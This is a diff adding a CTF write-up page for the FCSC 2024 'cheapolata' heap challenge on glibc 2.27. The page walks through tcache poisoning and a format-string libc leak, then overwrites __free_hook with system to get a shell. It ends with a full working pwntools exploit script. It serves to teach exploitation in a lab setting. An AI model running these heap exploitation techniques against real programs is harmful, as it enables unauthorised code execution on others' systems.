@@ -1,0 +1,153 @@
+<pre class="article-toc">
+    ~ FCSC 2024 - cheapolata ~
+
+    <span class="toc-rule">--[ Table of contents</span>
+      <span class="toc-num">1</span> - <a href="#the-__free_hook-wrapper">The __free_hook wrapper</a>
+      <span class="toc-num">2</span> - <a href="#tcache-poisoning">Tcache poisoning</a>
+      <span class="toc-num">3</span> - <a href="#leaking-libc">Leaking libc</a>
+      <span class="toc-num">4</span> - <a href="#gaining-rce">Gaining RCE</a>
+    <span class="toc-rule">~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~</span>
+</pre>
+
+<p>This challenge runs on glibc-2.27, double free protection and safe-linking are non-existent in this version, the challenge’s source code is provided.</p>
+
+<h3 id="the-__free_hook-wrapper">The __free_hook wrapper</h3>
+
+<p>The challenge implements its own libc <code class="language-plaintext highlighter-rouge">__free_hook</code> wrapper for “safety” but the wrapper trusts a plain global variable (<code class="language-plaintext highlighter-rouge">old_free_hook</code>) that lives on attacker writable memory</p>
+
+<h3 id="tcache-poisoning">Tcache poisoning</h3>
+
+<p>firstly, we corrupt the tcache bin to get an allocation landing directly on <code class="language-plaintext highlighter-rouge">old_free_hook</code>, and overwrite it with <code class="language-plaintext highlighter-rouge">printf@plt</code>, <code class="language-plaintext highlighter-rouge">free()</code> on a chunk containing <code class="language-plaintext highlighter-rouge">"%25$p"</code></p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">old_free_hook</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">sym</span><span class="p">[</span><span class="sh">'</span><span class="s">old_free_hook</span><span class="sh">'</span><span class="p">]</span>
+<span class="n">printf_plt</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">plt</span><span class="p">[</span><span class="sh">'</span><span class="s">printf</span><span class="sh">'</span><span class="p">]</span>
+<span class="n">__free_hook</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">sym</span><span class="p">[</span><span class="sh">'</span><span class="s">__free_hook</span><span class="sh">'</span><span class="p">]</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">chunk0</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">()</span>
+<span class="nf">free</span><span class="p">()</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">30</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">chunk1</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">()</span>
+<span class="nf">free</span><span class="p">()</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">old_free_hook</span><span class="p">))</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">dummy</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">printf_plt</span><span class="p">))</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">%25$p</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">()</span>
+</code></pre></div></div>
+
+<h3 id="leaking-libc">Leaking libc</h3>
+
+<p>now the program’s hook-restoration logic installs <code class="language-plaintext highlighter-rouge">__free_hook = old_free_hook</code> (now <code class="language-plaintext highlighter-rouge">printf@plt</code>) right before calling the real <code class="language-plaintext highlighter-rouge">free()</code>, so <code class="language-plaintext highlighter-rouge">free()</code> ends up calling <code class="language-plaintext highlighter-rouge">printf("%25$p")</code> on our data. this leaks a libc stack value which we use to calculate the libc base</p>
+<div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">#define MAX_FREE         6
+#define MAX_FREE_SIZE 0x40
+</span>
+<span class="kt">void</span> <span class="o">*</span><span class="n">a</span><span class="p">;</span>   <span class="c1">// single global pointer — every alloc/free acts on this</span>
+
+<span class="k">static</span> <span class="kt">void</span> <span class="nf">free_hook</span><span class="p">(</span><span class="kt">void</span> <span class="o">*</span><span class="n">ptr</span><span class="p">,</span> <span class="k">const</span> <span class="kt">void</span> <span class="o">*</span><span class="n">caller</span><span class="p">);</span>
+<span class="k">static</span> <span class="nf">void</span> <span class="p">(</span><span class="o">*</span><span class="n">old_free_hook</span><span class="p">)(</span><span class="kt">void</span> <span class="o">*</span><span class="n">ptr</span><span class="p">,</span> <span class="k">const</span> <span class="kt">void</span> <span class="o">*</span><span class="n">caller</span><span class="p">);</span>
+
+<span class="k">static</span> <span class="nf">__attribute__</span> <span class="p">((</span><span class="n">constructor</span><span class="p">))</span> <span class="kt">void</span>
+<span class="n">init_hook</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span>
+<span class="p">{</span>
+    <span class="n">old_free_hook</span> <span class="o">=</span> <span class="n">__free_hook</span><span class="p">;</span>
+    <span class="n">__free_hook</span> <span class="o">=</span> <span class="n">free_hook</span><span class="p">;</span>
+<span class="p">}</span>
+
+<span class="k">static</span> <span class="kt">void</span>
+<span class="nf">free_hook</span><span class="p">(</span><span class="kt">void</span> <span class="o">*</span><span class="n">ptr</span><span class="p">,</span> <span class="k">const</span> <span class="kt">void</span> <span class="o">*</span><span class="n">caller</span><span class="p">)</span>
+<span class="p">{</span>
+    <span class="kt">size_t</span> <span class="n">size</span> <span class="o">=</span> <span class="n">chunksize</span><span class="p">(</span><span class="n">mem2chunk</span><span class="p">(</span><span class="n">ptr</span><span class="p">));</span>
+
+    <span class="n">__free_hook</span> <span class="o">=</span> <span class="n">old_free_hook</span><span class="p">;</span>
+
+    <span class="k">if</span> <span class="p">(</span><span class="n">size</span> <span class="o">&lt;</span> <span class="n">MAX_FREE_SIZE</span><span class="p">)</span> <span class="p">{</span>
+        <span class="n">free</span><span class="p">(</span><span class="n">ptr</span><span class="p">);</span>
+    <span class="p">}</span> <span class="k">else</span> <span class="p">{</span>
+        <span class="n">errExit</span><span class="p">(</span><span class="s">"free error: too large"</span><span class="p">);</span>
+    <span class="p">}</span>
+
+    <span class="n">old_free_hook</span> <span class="o">=</span> <span class="n">__free_hook</span><span class="p">;</span>
+    <span class="n">__free_hook</span> <span class="o">=</span> <span class="n">free_hook</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">libc_start_main</span> <span class="o">=</span> <span class="nf">int</span><span class="p">(</span><span class="n">io</span><span class="p">.</span><span class="nf">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">==</span><span class="sh">"</span><span class="p">,</span> <span class="n">drop</span><span class="o">=</span><span class="bp">True</span><span class="p">),</span> <span class="mi">0</span><span class="p">)</span> 
+<span class="n">libc</span><span class="p">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">libc_start_main</span> <span class="o">-</span> <span class="mi">621607</span>
+<span class="n">log</span><span class="p">.</span><span class="nf">info</span><span class="p">(</span><span class="sa">f</span><span class="sh">'</span><span class="s">libc base: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="n">libc</span><span class="p">.</span><span class="n">address</span><span class="p">)</span><span class="si">}</span><span class="sh">'</span><span class="p">)</span>
+</code></pre></div></div>
+
+<h3 id="gaining-rce">Gaining RCE</h3>
+
+<p>we now repeat the same tcache-poisoning primitive against the real <code class="language-plaintext highlighter-rouge">__free_hook</code>, overwriting it directly with <code class="language-plaintext highlighter-rouge">system@libc</code> 
+allocate a chunk containing “/bin/sh” and free it → <code class="language-plaintext highlighter-rouge">system("/bin/sh")</code></p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">30</span><span class="sh">"</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">__free_hook</span><span class="p">))</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">30</span><span class="sh">"</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">dummy2</span><span class="sh">"</span><span class="p">)</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">30</span><span class="sh">"</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">system</span><span class="p">))</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">20</span><span class="sh">"</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">/bin/sh</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="nf">free</span><span class="p">()</span>
+</code></pre></div></div>
+
+<p>we then construct the final solve script to exploit the binary:</p>
+
+<p>~~~ solve.py~~~</p>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="p">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="sh">'</span><span class="s">debug</span><span class="sh">'</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./cheapolata</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">libc</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./libc-2.27.so</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">ld</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./ld-2.27.so</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="k">if</span> <span class="n">args</span><span class="p">.</span><span class="n">REMOTE</span><span class="p">:</span>
+    <span class="n">io</span> <span class="o">=</span> <span class="nf">remote</span><span class="p">(</span><span class="sh">'</span><span class="s">localhost</span><span class="sh">'</span><span class="p">,</span> <span class="mi">4000</span><span class="p">)</span>
+<span class="k">else</span><span class="p">:</span>
+    <span class="n">io</span> <span class="o">=</span> <span class="nf">process</span><span class="p">([</span><span class="n">ld</span><span class="p">.</span><span class="n">path</span><span class="p">,</span> <span class="n">elf</span><span class="p">.</span><span class="n">path</span><span class="p">],</span> <span class="n">env</span><span class="o">=</span><span class="p">{</span><span class="sh">'</span><span class="s">LD_PRELOAD</span><span class="sh">'</span><span class="p">:</span> <span class="n">libc</span><span class="p">.</span><span class="n">path</span><span class="p">})</span>
+
+<span class="k">def</span> <span class="nf">malloc</span><span class="p">(</span><span class="n">size</span><span class="p">,</span> <span class="n">data</span><span class="p">):</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt;&gt;&gt; </span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">1</span><span class="sh">'</span><span class="p">)</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">Size: </span><span class="sh">'</span><span class="p">,</span> <span class="n">size</span><span class="p">)</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">Content: </span><span class="sh">'</span><span class="p">,</span> <span class="n">data</span><span class="p">)</span>
+
+<span class="k">def</span> <span class="nf">free</span><span class="p">():</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt;&gt;&gt; </span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">2</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="n">old_free_hook</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">sym</span><span class="p">[</span><span class="sh">'</span><span class="s">old_free_hook</span><span class="sh">'</span><span class="p">]</span>
+<span class="n">printf_plt</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">plt</span><span class="p">[</span><span class="sh">'</span><span class="s">printf</span><span class="sh">'</span><span class="p">]</span>
+<span class="n">__free_hook</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">sym</span><span class="p">[</span><span class="sh">'</span><span class="s">__free_hook</span><span class="sh">'</span><span class="p">]</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">chunk0</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">()</span>
+<span class="nf">free</span><span class="p">()</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">30</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">chunk1</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">()</span>
+<span class="nf">free</span><span class="p">()</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">old_free_hook</span><span class="p">))</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">dummy</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">printf_plt</span><span class="p">))</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">%25$p</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">()</span>
+
+<span class="n">libc_start_main</span> <span class="o">=</span> <span class="nf">int</span><span class="p">(</span><span class="n">io</span><span class="p">.</span><span class="nf">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">==</span><span class="sh">"</span><span class="p">,</span> <span class="n">drop</span><span class="o">=</span><span class="bp">True</span><span class="p">),</span> <span class="mi">0</span><span class="p">)</span> 
+<span class="n">libc</span><span class="p">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">libc_start_main</span> <span class="o">-</span> <span class="mi">621607</span>
+<span class="n">log</span><span class="p">.</span><span class="nf">info</span><span class="p">(</span><span class="sa">f</span><span class="sh">'</span><span class="s">libc base: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="n">libc</span><span class="p">.</span><span class="n">address</span><span class="p">)</span><span class="si">}</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="n">system</span> <span class="o">=</span> <span class="n">libc</span><span class="p">.</span><span class="n">sym</span><span class="p">.</span><span class="n">system</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">30</span><span class="sh">"</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">__free_hook</span><span class="p">))</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">30</span><span class="sh">"</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">dummy2</span><span class="sh">"</span><span class="p">)</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">30</span><span class="sh">"</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">system</span><span class="p">))</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">20</span><span class="sh">"</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">/bin/sh</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="nf">free</span><span class="p">()</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
